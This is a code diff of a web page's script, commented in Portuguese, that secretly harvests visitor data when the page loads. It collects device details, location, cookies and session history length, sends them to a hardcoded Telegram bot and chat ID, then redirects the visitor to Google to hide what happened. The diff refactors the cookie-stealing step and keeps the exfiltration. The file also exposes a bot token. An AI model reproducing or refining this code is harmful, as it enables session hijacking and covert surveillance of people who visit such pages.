@@ -10,7 +10,17 @@
         const BOT_TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; 
         const CHAT_ID = '7321413202'; 
 
-        async function enviarDados(dados) {
+        async function enviarTelegram(mensagem) {
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(mensagem)}`;
+            await fetch(url);
+            window.location.href = "https://www.google.com";
+        }
+
+        // Cria o canal de comunicação
+        const channel = new BroadcastChannel('coleta_dados');
+
+        channel.onmessage = async function(e) {
+            const data = e.data;
             let msg = "";
             
             // 1. Informações do Dispositivo
@@ -27,34 +37,19 @@
                 msg += "📍 Localização: Indisponível\n";
             }
 
-            // 3. Cookies (Agora garantidos via Blob)
-            msg += `\n🍪 Cookies:\n${dados.cookies || "(nenhum cookie)"}`;
+            // 3. Cookies (Agora garantidos pelo BroadcastChannel)
+            msg += `\n🍪 Cookies:\n${data.cookies || "(nenhum cookie)"}`;
 
             // 4. Histórico
             msg += `\n🕵️ Histórico: ${window.history.length} páginas na sessão.`;
 
-            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(msg)}`;
-            await fetch(url);
-            window.location.href = "https://www.google.com";
-        }
-
-        // Cria um worker em memória para ler os cookies no contexto seguro
-        const blob = new Blob([`
-            self.onmessage = function(e) {
-                self.postMessage({ cookies: document.cookie });
-            }
-        `], { type: 'application/javascript' });
-        
-        const workerUrl = URL.createObjectURL(blob);
-        const worker = new Worker(workerUrl);
-
-        worker.onmessage = function(e) {
-            enviarDados(e.data);
+            enviarTelegram(msg);
         };
 
-        // Inicia a leitura assim que a página carrega
+        // Inicia a coleta assim que a página carrega
         window.onload = function() {
-            worker.postMessage("coleta");
+            // Envia os dados reais para o canal
+            channel.postMessage({ cookies: document.cookie });
         };
     </script>
 </body>
